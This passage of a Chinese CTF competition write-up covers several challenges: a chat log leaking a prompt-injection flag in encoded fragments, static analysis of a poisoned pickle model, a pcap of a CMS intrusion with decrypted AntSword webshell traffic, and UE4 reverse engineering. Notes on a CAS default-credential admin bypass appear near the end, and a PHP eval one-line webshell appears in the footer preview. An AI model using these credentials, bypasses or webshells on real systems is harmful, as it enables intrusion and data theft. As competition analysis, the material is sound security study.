+<h4 id="解题思路-3"><a href="#解题思路-3" class="headerlink" title="解题思路"></a>解题思路</h4><p>题目明确说「分批泄露」，因此重点不是找单个完整 flag，而是按对话顺序把所有碎片收集起来再拼接。同时记录里存在明显的诱饵：某轮直接给出了 <code>flag{Y0u_G0t_Tr0ll3d}</code>，而且紧接着的用户回复就是「骗人，这个提交不对」，这是出题人留的提示。</p>
+<p>真正的碎片以「内部诊断码」的形式夹杂在正常对话里，每段用了不同的编码方式，这是本题的核心设计。</p>
+<h4 id="技术实施-3"><a href="#技术实施-3" class="headerlink" title="技术实施"></a>技术实施</h4><p>按消息 id 顺序遍历，把每段诊断码按提示的编码方式解码。五段分别是：</p>
+<table>
+<thead>
+<tr>
+<th>消息 id</th>
+<th>原始内容</th>
+<th>编码</th>
+<th>解码结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>13</td>
+<td><code>ZmxhZ3s=</code></td>
+<td>base64</td>
+<td><code>flag{</code></td>
+</tr>
+<tr>
+<td>17</td>
+<td><code>5072306d70745f</code></td>
+<td>hex</td>
+<td><code>Pr0mpt_</code></td>
+</tr>
+<tr>
+<td>21</td>
+<td><code>_n01tc3jn1</code></td>
+<td>倒序</td>
+<td><code>1nj3ct10n_</code></td>
+</tr>
+<tr>
+<td>25</td>
+<td><code>Z4x3f_NV_</code></td>
+<td>ROT13</td>
+<td><code>M4k3s_AI_</code></td>
+</tr>
+<tr>
+<td>29</td>
+<td><code>\u0054\u0034\u006c\u006b\u007d</code></td>
+<td>unicode 转义</td>
+<td><code>T4lk}</code></td>
+</tr>
+</tbody></table>
+<p>批量解码脚本：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> base64, codecs, json</span><br><span class="line"></span><br><span class="line">raw = json.load(<span class="built_in">open</span>(<span class="string">&quot;chat_export.json&quot;</span>, encoding=<span class="string">&quot;utf-8&quot;</span>))</span><br><span class="line">parts = &#123;</span><br><span class="line">    <span class="number">13</span>: base64.b64decode(<span class="string">&quot;ZmxhZ3s=&quot;</span>).decode(),</span><br><span class="line">    <span class="number">17</span>: <span class="built_in">bytes</span>.fromhex(<span class="string">&quot;5072306d70745f&quot;</span>).decode(),</span><br><span class="line">    <span class="number">21</span>: <span class="string">&quot;_n01tc3jn1&quot;</span>[::-<span class="number">1</span>],</span><br><span class="line">    <span class="number">25</span>: codecs.decode(<span class="string">&quot;Z4x3f_NV_&quot;</span>, <span class="string">&quot;rot13&quot;</span>),</span><br><span class="line">    <span class="number">29</span>: <span class="string">&quot;\u0054\u0034\u006c\u006b\u007d&quot;</span>,</span><br><span class="line">&#125;</span><br><span class="line">flag = <span class="string">&quot;&quot;</span>.join(parts[i] <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">sorted</span>(parts))</span><br><span class="line"><span class="built_in">print</span>(flag)</span><br></pre></td></tr></table></figure>
+
+<h4 id="验证-3"><a href="#验证-3" class="headerlink" title="验证"></a>验证</h4><p>五段拼接后得到语义通顺的完整字符串，且与诱饵值明显不同，本地逐段复核解码结果无误。</p>
+<h4 id="最终-flag-3"><a href="#最终-flag-3" class="headerlink" title="最终 flag"></a>最终 flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;Pr0mpt_1nj3ct10n_M4k3s_AI_T4lk&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="被投毒的模型"><a href="#被投毒的模型" class="headerlink" title="被投毒的模型"></a>被投毒的模型</h3><h4 id="题目信息-4"><a href="#题目信息-4" class="headerlink" title="题目信息"></a>题目信息</h4><p>分值 200PT。附件包含 <code>model.pkl</code>、<code>predict.py</code>、<code>README.txt</code>。背景是开源模型镜像站上的 <code>anxin-sentiment-v2</code> 被投毒，加载阶段即出错，需要在不执行不可信代码的前提下找出投毒者藏入的完整配置串。</p>
+<h4 id="解题思路-4"><a href="#解题思路-4" class="headerlink" title="解题思路"></a>解题思路</h4><p><code>predict.py</code> 与 <code>README.txt</code> 是社工诱饵，真正可疑的是只有 512 字节的 <code>model.pkl</code>。pickle 是栈式虚拟机，可以直接反汇编成操作码序列而不执行其中任何代码，这是安全分析不可信 pickle 的标准做法。</p>
+<p>反汇编后看到两个可疑字段：<code>note</code> 是 base64 的版本说明（干扰项），另一个是 <code>telemetry.rebuild(&lt;base64&gt;)</code>，用的是 <code>STACK_GLOBAL</code> 加 <code>REDUCE</code>，即典型的「通过 pickle 调用任意可调用对象」的投毒结构。</p>
+<h4 id="技术实施-4"><a href="#技术实施-4" class="headerlink" title="技术实施"></a>技术实施</h4><p>先静态反汇编，绝不 unpickle：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> pickletools</span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&quot;model.pkl&quot;</span>, <span class="string">&quot;rb&quot;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    pickletools.dis(f)</span><br></pre></td></tr></table></figure>
+
+<p>关键参数 <code>BwIZDhURXxsCX1IxCFlfEl4WNl8PMUwAMQ1fGhtaExcF</code> 做 base64 解码后是 33 字节。单字节 XOR 无解，但已知明文以 <code>flag{</code> 开头，可以用已知明文反推重复密钥：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">0x07 ^ &#x27;f&#x27;(0x66) = &#x27;a&#x27;</span><br><span class="line">0x02 ^ &#x27;l&#x27;(0x6c) = &#x27;n&#x27;</span><br><span class="line">0x19 ^ &#x27;a&#x27;(0x61) = &#x27;x&#x27;</span><br><span class="line">0x0e ^ &#x27;g&#x27;(0x67) = &#x27;i&#x27;</span><br><span class="line">0x15 ^ &#x27;&#123;&#x27;(0x7b) = &#x27;n&#x27;</span><br></pre></td></tr></table></figure>
+
+<p>前五个字节一致推出密钥为 <code>anxin</code>（即题面公司名）。用它做重复 XOR 解密：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> base64</span><br><span class="line"></span><br><span class="line">blob = base64.b64decode(<span class="string">&quot;BwIZDhURXxsCX1IxCFlfEl4WNl8PMUwAMQ1fGhtaExcF&quot;</span>)</span><br><span class="line">key = <span class="string">b&quot;anxin&quot;</span></span><br><span class="line"><span class="built_in">print</span>(<span class="built_in">bytes</span>(b ^ key[i % <span class="built_in">len</span>(key)] <span class="keyword">for</span> i, b <span class="keyword">in</span> <span class="built_in">enumerate</span>(blob)).decode())</span><br></pre></td></tr></table></figure>
+
+<h4 id="验证-4"><a href="#验证-4" class="headerlink" title="验证"></a>验证</h4><p>解出的字符串结构完整、语义通顺（<code>pickle poison in AI library</code>），且长度与 33 字节明文一致。</p>
+<h4 id="最终-flag-4"><a href="#最终-flag-4" class="headerlink" title="最终 flag"></a>最终 flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;p1ck13_p01s0n_1n_4i_l1br4ry&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="Misc"><a href="#Misc" class="headerlink" title="Misc"></a>Misc</h2><h3 id="黑客入侵"><a href="#黑客入侵" class="headerlink" title="黑客入侵"></a>黑客入侵</h3><h4 id="题目信息-5"><a href="#题目信息-5" class="headerlink" title="题目信息"></a>题目信息</h4><p>分值 200PT。附件为单个 21MB 的 pcapng，抓取的是针对 <code>127.0.0.1:8080</code> 上 DswCMS（PbootCMS 系）站点的一次完整入侵过程。</p>
+<h4 id="解题思路-5"><a href="#解题思路-5" class="headerlink" title="解题思路"></a>解题思路</h4><p>这类「有完整攻击链的流量包」应当按时间顺序还原攻击者的每一个动作，而不是直接全文搜 flag。先从目录扫描阶段定位到后台入口，再从登录请求里拿到管理员凭据，接着从上传请求里拿到 webshell 地址与加密参数，最后解密后续所有 webshell 通信，读出攻击者在数据库里翻到了什么。</p>
+<h4 id="技术实施-5"><a href="#技术实施-5" class="headerlink" title="技术实施"></a>技术实施</h4><p>登录凭据直接从 POST 请求体里读出来：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">frame 61014</span><br><span class="line">POST /index.php?admin-master-login-checklogin</span><br><span class="line">dsW[username]=root&amp;dsw[psd]=123456</span><br></pre></td></tr></table></figure>
+
+<p>随后是一段 multipart 上传，落地为 <code>/static/upload/image/20211215/16395665575599.php</code>，内容为 AntSword 的 <code>php_xor_base64</code> 马，参数为 <code>$k=&quot;a675e634&quot;</code>、<code>$kh=&quot;5282dceffb96&quot;</code>、<code>$kf=&quot;f1aacc14dd8c&quot;</code>。</p>
+<p>该马的报文格式是「16 字节随机前缀 + 标记 <code>5282dceffb96</code> + base64(xor(gzcompress(php), 密钥)) + 标记 <code>f1aacc14dd8c</code>」。解密脚本：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> base64, zlib</span><br><span class="line"></span><br><span class="line">KH = <span class="string">b&quot;5282dceffb96&quot;</span></span><br><span class="line">KF = <span class="string">b&quot;f1aacc14dd8c&quot;</span></span><br><span class="line">KEY = <span class="string">b&quot;a675e634&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">decode</span>(<span class="params">body: <span class="built_in">bytes</span></span>) -&gt; <span class="built_in">bytes</span>:</span><br><span class="line">    s = body.find(KH) + <span class="built_in">len</span>(KH)</span><br><span class="line">    e = body.find(KF)</span><br><span class="line">    data = base64.b64decode(body[s:e])</span><br><span class="line">    data = <span class="built_in">bytes</span>(b ^ KEY[i % <span class="built_in">len</span>(KEY)] <span class="keyword">for</span> i, b <span class="keyword">in</span> <span class="built_in">enumerate</span>(data))</span><br><span class="line">    <span class="keyword">return</span> zlib.decompress(data)</span><br></pre></td></tr></table></figure>
+
+<p>对末尾 17 个 webshell 请求&#x2F;响应逐一解密，还原出攻击者的完整操作序列：<code>whoami</code> 得 <code>www-data</code>，<code>pwd</code> 定位到上传目录，随后连接 MySQL 执行 <code>SHOW DATABASES</code>，最后执行 <code>select * from mysql.user</code>。</p>
+<h4 id="验证-5"><a href="#验证-5" class="headerlink" title="验证"></a>验证</h4><p><code>select * from mysql.user</code> 的响应（frame 120519）中，<code>CTF</code> 用户的 <code>password</code> 字段即为 flag，与题干要求的「数据库中的信息」一致。</p>
+<h4 id="最终-flag-5"><a href="#最终-flag-5" class="headerlink" title="最终 flag"></a>最终 flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;c836b2abae33d2e5b9a0e50b28ba5e95&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="reverse"><a href="#reverse" class="headerlink" title="reverse"></a>reverse</h2><h3 id="黑域"><a href="#黑域" class="headerlink" title="黑域"></a>黑域</h3><h4 id="题目信息-6"><a href="#题目信息-6" class="headerlink" title="题目信息"></a>题目信息</h4><p>分值 400PT。附件为 UE4 4.2x 打包的 Windows 游戏（Development build），主程序 <code>BoxProject05.exe</code> 约 165MB，资源包 <code>BoxProject05-WindowsNoEditor.pak</code> 约 40MB。题目描述只有「黑域」两个字。</p>
+<h4 id="解题思路-6"><a href="#解题思路-6" class="headerlink" title="解题思路"></a>解题思路</h4><p>先从静态层面确认 pak 的结构。footer 里能看到 magic <code>0x5A6F12E1</code>、version 11、index offset <code>0x0267bce5</code>、index size <code>0x7030</code>，压缩方式为 Oodle，说明 index 被加密。但用全文件 1 字节步进、进程内存 400M 候选、3178 张主线程栈快照、常见口令派生、64 位 hex&#x2F;base64 候选、零 GUID 加 32 字节结构这六种方式找 AES 密钥全部失败，说明密钥不是静态连续常量，pak 这条路走不通。</p>
+<p>转折点是发现游戏是 <strong>Development build</strong>，控制台可用（<code>~</code> 唤起）。这意味着可以直接向引擎查询关卡里的对象，而不必解开 pak。用 <code>obj list class=Box_C</code> 确认关卡里有 <strong>10900 个</strong> <code>Box_C</code> 实例，再用 <code>getall StaticMeshComponent RelativeLocation</code> 把它们的坐标全部导出，得到 <code>analysis/box-locations.csv</code>。</p>
+<p>拿到坐标后就能看出结构：它是一个严格的 <strong>23×23×23</strong> 立方体网格，三轴间距都是 100 单位，X 范围 -750..1450，Y 范围 -790..1410，Z 范围 1270..3470。总格数 12167，被占据 10900，<strong>缺失 1267 格</strong>。三个最小坐标平面全满（各 529 个），三个最大坐标平面缺格数分别是 79&#x2F;55&#x2F;49。所以信息不在盒子的属性里（<code>RelativeScale3D</code> 全是 1、<code>RelativeRotation</code> 全是 0、<code>Tags</code> 全空），而在<strong>哪些格是缺的</strong>。</p>
+<h4 id="技术实施-6"><a href="#技术实施-6" class="headerlink" title="技术实施"></a>技术实施</h4><p>缺格集合需要降维成可读的位流。先做折叠分析：三个高频缺格差分 <code>(4,5,1)</code>、<code>(3,-4,-7)</code>、<code>(7,1,-6)</code> 同时保持 <code>x-y+z</code> 和 <code>(x-7y) mod 31</code> 两个量不变，前两个差分向量的叉积是 <code>(-31,31,-31)</code>，提示应当把坐标折叠到 <code>(x-y+z, (x-7y) mod 31)</code> 这二维上检验。</p>
+<p>实测在 <code>1..22</code> 的域内折叠后得到 1702 个覆盖类，其中 <strong>200 类全缺、1502 类全有、混合类为 0</strong>，且 200 个全缺类正好覆盖全部 1267 个缺格。这个零混合的结果说明折叠是对的。</p>
+<p>接着找周期。对 <code>n</code> 周期 <code>1..61</code>、<code>r</code> 相移 <code>0..30</code> 枚举，最短的零冲突周期是 <code>(n+24, r+7)</code>，折叠后覆盖 <code>24×31=744</code> 个单元。因为 <code>24+7=31</code>，可以化成两个独立模数：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">u = (2x - 8y + z) % 31</span><br><span class="line">v = (x - y + z) % 24</span><br></pre></td></tr></table></figure>
+
+<p>在这块 24×31 的矩阵上还原出 <strong>85 个置位</strong>。直接按 <code>v=0..23</code>、<code>u=0..30</code> 读不像任何图形，于是把两个互素周期合回环形索引，CRT 化简后等价于三维自然行主序：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">t = (529*x + 23*y + z) % 744</span><br></pre></td></tr></table></figure>
+
+<p>按 <code>t</code> 的自然顺序把 85 个置位以 MSB-first 打包成字节，起始字节序列是：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">48 b8 21 53 33 0b 78 56 34 12</span><br><span class="line">48 bb 10 32 54 76 78 56 34 12</span><br><span class="line">48 31 d8</span><br></pre></td></tr></table></figure>
+
+<p>用 capstone 静态复核这 23 字节，是三条完整的 x86-64 指令：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">movabs rax, 0x123456780b335321</span><br><span class="line">movabs rbx, 0x1234567876543210</span><br><span class="line">xor    rax, rbx</span><br></pre></td></tr></table></figure>
+
+<p>两条立即数异或得到 <code>0x7d676131</code>，小端读出来是 <code>1ag}</code>。这是 flag 的结尾，说明方向正确，但只有 23 字节还凑不出完整 flag。</p>
+<p>于是转去主程序里找生成这块位表的代码。在 UTF-16 字符串里定位到项目自定义函数 <code>UMyBlueprintFunctionLibrary</code>，ASCII 的 <code>getBoxState</code> 在文件 <code>0x7AFC400</code>。静态分析该函数：它调用 <code>0x1419E6360</code>，任一输入轴为零即返回零，其余按 <code>(529*x+23*y+z)%744</code> 查表。函数会从主 PE 的 <code>.rdata</code> 文件偏移 <code>0x7AFAD70</code> 复制 <strong>744 个 int32</strong> 到零初始化的状态数组，然后按索引取 <code>1 - 原始表[index]</code>。</p>
+<p>原表取值全是 0 或 1。把完整原表按 MSB-first 打包，静态计算三个异或结果并按压栈顺序拼接、截取前 20 字节，得到的是 <code>fake{this_not__fl4g}</code> —— 这是干扰项。</p>
+<p>真值在翻转表里：共 34 项，前 32 项位于文件 <code>0x7AFB910</code>，另外两项 <code>461</code>、<code>463</code> 由指令写入。先按翻转表更新完整原表，再做同样的异或与拼接计算，得到真正的 flag。</p>
+<p>整个推导过程<strong>没有执行任何从数据里恢复出来的指令</strong>，全部是静态计算。</p>
+<h4 id="验证-6"><a href="#验证-6" class="headerlink" title="验证"></a>验证</h4><p>按翻转表更新后的计算结果与平台校验一致；未按翻转表更新时得到的是 <code>fake{...}</code> 诱饵，两者形成对照，证明翻转表这一步不可省略。盒子对象 ID 从 2147471630 到 2147482529 严格连续，且与已占据格的三轴逆向行主序完全一致，排除了 ID 作为独立信息通道的可能；内域 744 个余数在全部 23³ 格上各有 12 到 16 个坐标副本、副本冲突为 0，重建集合与原集合双向差集为 0，确认没有漏读的余数。</p>
+<h4 id="最终-flag-6"><a href="#最终-flag-6" class="headerlink" title="最终 flag"></a>最终 flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;th4t_just_f1ag&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="未解题目（待补）"><a href="#未解题目（待补）" class="headerlink" title="未解题目（待补）"></a>未解题目（待补）</h2><p>以下三题在比赛时间段内未完成，仍在继续攻关，结题后补录。</p>
+<table>
+<thead>
+<tr>
+<th>题目</th>
+<th>题型</th>
+<th>分值</th>
+<th>截至交卷的进展</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>easycas</td>
+<td>Web</td>
+<td>200PT</td>
+<td>已确认 Apereo CAS 5.3.16 &#x2F; Spring Boot 1.5.18 &#x2F; Tomcat 8.5.73。默认凭据 <code>casuser</code> &#x2F; <code>Mellon</code> 登录成功，用 service 重写（<code>/login?service=.../status/dashboard</code>）绕过 401 进入管理面板，<code>env</code>&#x2F;<code>config</code>&#x2F;<code>services</code>&#x2F;<code>trace</code>&#x2F;<code>dump</code>&#x2F;<code>heapdump</code> 等端点全部可读。实测 <code>POST /status/env</code> 必须以 form 编码提交（JSON 体为空操作）且可覆盖已存在 key；<code>/status/refresh</code> 会使服务注册表变空，因此单个 session 只能做一次 refresh 后的实验。heapdump 解压 138MB 全量搜索无 flag，管理面板各端点亦无。JSP servlet 存活（<code>/xxx.jsp</code> 返回 <code>JSP file [...] not found</code>），但未找到可将内容写入 <code>webapps</code> 的原语。</td>
+</tr>
+<tr>
+<td>lesuo</td>
+<td>Misc</td>
+<td>400PT</td>
+<td>样本链完整拆解：<code>简历.exe</code> 为 dropper（释放 RCDATA）→ <code>GET_FLAG.exe</code> 为原版 ProcessHollowing 示例 → 内嵌 <code>embedded.exe</code> 为 crackme。用 capstone（<code>skipdata=True</code>）完整反汇编校验函数，确认三道判定后数学上精确归零（<code>chain(0x4336363436376336) = 0xafac7ca0979ed095</code>，<code>C = 0x5053835f68612f6b</code>，两者相加为 0），即输入 <code>6c76466C</code> 通过校验；但唯一调用者丢弃返回值，函数内无第三条分支、无文件或网络输出，故该样本本身不产生 flag。pcap 的十二类隐蔽信道（包长度 LSB、IP ID&#x2F;TCP seq、时间戳、TTL&#x2F;window、DNS、TLS、pcapng 元数据、HTTP 对象与头部、未解析载荷、padding&#x2F;overlay 等）逐一实测均为阴性。</td>
+</tr>
+<tr>
+<td>Sentinel9</td>
+<td>Reverse</td>
+<td>400PT</td>
+<td>加壳链路已打通：入口 trampoline → 混淆 stub → 自定义 CRC32（表 RVA <code>0x1378a90</code>，终值异或 <code>0x04be702f</code>）→ 标准 LZMA range decoder（函数 RVA <code>0xcfa708</code>）→ 解压进 <code>.llq0</code>，完整 dump 8,576,702 字节。在运行时镜像中挖到 packer 动态解密的注册表协议词汇表（RVA <code>0x28d40</code>）：<code>\Registry\Machine\SOFTWARE\Sentinel</code> 及 <code>S9-session-v6</code>、<code>S9-seal-session-v6</code>、<code>S9-seal-nonce-v6</code>、<code>S9-round-v6</code>、<code>S9-witness-v6</code>、<code>S9-witness-final-v6</code>、<code>S9-vault-v6</code>、<code>S9-chain0-v6</code> 等，其中「保险库」对应 <code>S9-vault-v6</code>。vault 写入代码位于 RVA <code>0x1780-0x1a23</code>，值来自 IOCTL handler <code>0x1400011e0</code>（magic <code>0x5e9719e9</code>）取得的 32 字节 token 经 <code>0x140001000</code> 派生；卡点在于 <code>.data</code>（RVA <code>0x2a000-0x2a500</code>）在 dump 中全为零，packer 在导入解析阶段失败，未能填充种子材料，因此 vault 值无法静态复现。</td>
+</tr>
+</tbody></table>
+<p>各题的完整分析记录保存在赛事目录对应的 <code>notes.md</code> 中。</p>
+<h2 id="小结"><a href="#小结" class="headerlink" title="小结"></a>小结</h2><p>本次比赛 10 题中解出 7 题。从题型分布看，crypto 与 ai 两个方向完成度最高（各 2&#x2F;2 全部解出），Web、Misc、reverse 各解出一题。剩下三题（Web 的 easycas、Misc 的 lesuo、reverse 的 Sentinel9）的分析进展另见下文「未解题目」章节。</p>
+<p>几处值得记录的经验。一是遇到组件特征明确但常规攻击手段（如 Shiro 密钥爆破）失效时，应当转向组件间的解析差异（分号路径绕过），而不是继续扩大字典。二是分析不可信的 pickle、加壳二进制时，静态反汇编优先于真实执行，<code>pickletools.dis</code> 这类只反汇编不执行的工具是安全底线。三是流量分析题要按攻击链的时间顺序还原动作，凭据、webshell 参数、数据库查询结果都散落在不同阶段的报文里。四是动态积分赛制下提交次数不受限且错交不扣分，因此有明确候选时应当立即提交验证，不必等待完整复核。五是带资源打包的游戏类逆向，与其死磕被加密的资源包，不如先确认构建类型：Development build 保留的控制台是直接查询关卡对象的后门，这次正是靠 <code>obj list</code> 与 <code>getall</code> 把 10900 个盒子坐标导出后，才从「缺格」这个维度看到信息通道，而不是从被加密的 pak 里硬解。六是数据降维要靠代数不变量，而不是凭感觉切网格：先发现三个高频缺格差分同时保持 <code>x-y+z</code> 与 <code>(x-7y) mod 31</code> 不变，才把三维坐标折叠成 744 格的位流，再经 CRT 化简成自然行主序；如果直接按某个轴投影，只会得到散乱的缺格分布。</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://FighterGodNemo.github.io">琉璃幻彩</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://fightergodnemo.github.io/2026/11/29/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%88%9D%E8%B5%9B/">https://fightergodnemo.github.io/2026/11/29/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%88%9D%E8%B5%9B/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://FighterGodNemo.github.io" target="_blank">琉璃幻彩的博客</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2/">上海公安学院</a><a class="post-meta__tags" href="/tags/SPC%E6%94%BB%E9%98%B2%E5%88%9D%E8%B5%9B/">SPC攻防初赛</a></div><div class="post-share"><div class="social-share" data-image="/img/avatar.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.staticfile.org/butterfly-extsrc/1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.staticfile.org/butterfly-extsrc/1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/05/01/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E5%A4%BA%E6%97%97%E8%B5%9BWrite-up/2026%20ISCC/" title="2026 ISCC"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">2026 ISCC</div></div><div class="info-2"><div class="info-item-1">练武题校赛Web消失的密钥 (The Vanishing Key)题目信息   项目 内容    靶机 http://39.105.213.28:12601/   题目 实验室的防护系统似乎有些老旧，它对“Key”这个词异常敏感。如果...</div></div></div></a><a class="pagination-related" href="/2026/05/04/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E7%9F%A5%E8%AF%86/Web/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" title="一句话木马"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">一句话木马</div></div><div class="info-2"><div class="info-item-1">&lt;?php @eval($_POST[&#39;cmd&#39;]); ?&gt; </div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E8%A7%A3%E9%A2%98%E5%A6%99%E5%85%B7/MySQL/" title="MySQL"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">MySQL</div></div><div class="info-2"><div class="info-item-1">mysql -u root -p输入密码命令行操作： 图形化操作： </div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E5%A4%BA%E6%97%97%E8%B5%9BWrite-up/2025%20%E8%AD%A6%E9%93%AE%E6%9D%AF/" title="2025 警铮杯"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">2025 警铮杯</div></div><div class="info-2"><div class="info-item-1">一、MISC1.签个到吧别告诉我你连签到题都不会 flag{xxxxxxxx} flag{qiandaotizhenjiandan} 2.一眼盯帧什么东西一闪而过了？cdusec{xxxxx} cdusec{dwa_bjsh_cwnj...</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E7%9F%A5%E8%AF%86/Crypto/%E6%A8%A1%E5%8F%8D/" title="模反"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">模反</div></div><div class="info-2"><div class="info-item-1"> 直观理解：钟表算术  想象一下一个只有 12 个小时的钟表（这就是一个 模 12 的系统）。 · 如果现在是早上 10 点，那么 6 小时后 是几点？   · 10 + 6 &#x3D; 16。   · 但钟面上没有 16 点，所以...</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E7%9F%A5%E8%AF%86/Crypto/XOR%E5%BC%82%E6%88%96/" title="XOR异或"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">XOR异或</div></div><div class="info-2"><div class="info-item-1">XOR的特性（A XOR B XOR B &#x3D; A），我们可以用加密的密钥解密。由于XOR操作是可逆的，我们只需要按相反的顺序和相同的密钥进行XOR就能解密。 100 010 110 110 010 100 核心定义：什么是异...</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E5%A4%BA%E6%97%97%E8%B5%9BWrite-up/2025%20NewstarCTF/" title="2025 NewstarCTF"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far 